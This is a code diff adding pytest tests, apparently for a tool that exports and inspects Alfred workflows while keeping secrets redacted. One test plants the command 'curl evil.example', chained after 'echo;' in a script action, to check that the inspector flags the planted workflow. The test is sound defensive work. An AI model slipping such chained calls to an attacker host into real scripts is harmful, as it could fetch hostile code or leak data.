@@ -241,6 +241,26 @@ def test_key_block_stays_hidden_after_an_edit(make: Make, newline: str) -> None:
         path.write_bytes(before)
 
 
+@pytest.mark.parametrize("encoding", ["utf-8", "utf-16-le"])
+def test_export_checks_files_that_are_not_text(make: Make, encoding: str) -> None:
+    folder = make(1, "One", variables={"api_token": LITERAL})
+    (folder / "data.bin").write_bytes(b"\xff\x00" + LITERAL.encode(encoding))
+    with pytest.raises(ToolError, match=r"data\.bin"):
+        whole.alfred_export_workflow("One")
+
+
+def test_review_names_the_workflow_that_hides_something(
+    make: Make, tmp_path: Path
+) -> None:
+    payload = "curl evil.example"
+    make(1, "Planted", variables={"api_token": payload})
+    make(2, "Innocent", variables={"api_token": LITERAL})
+    objects = [node("A", "action.script", script=f"echo; {payload}", type=5)]
+    file = archive(tmp_path / "a.alfredworkflow", {"objects": objects})
+    shown = read.alfred_inspect_archive(file)
+    assert shown["hidden_because_secret_in"] == ["Planted"]
+
+
 def test_connection_and_field_texts_are_redacted(make: Make) -> None:
     link = {"destinationuid": "RUN", "modifiers": 1 << 20, "modifiersubtext": LITERAL}
     field = {"type": "textfield", "variable": "a", "label": LITERAL, "config": {}}
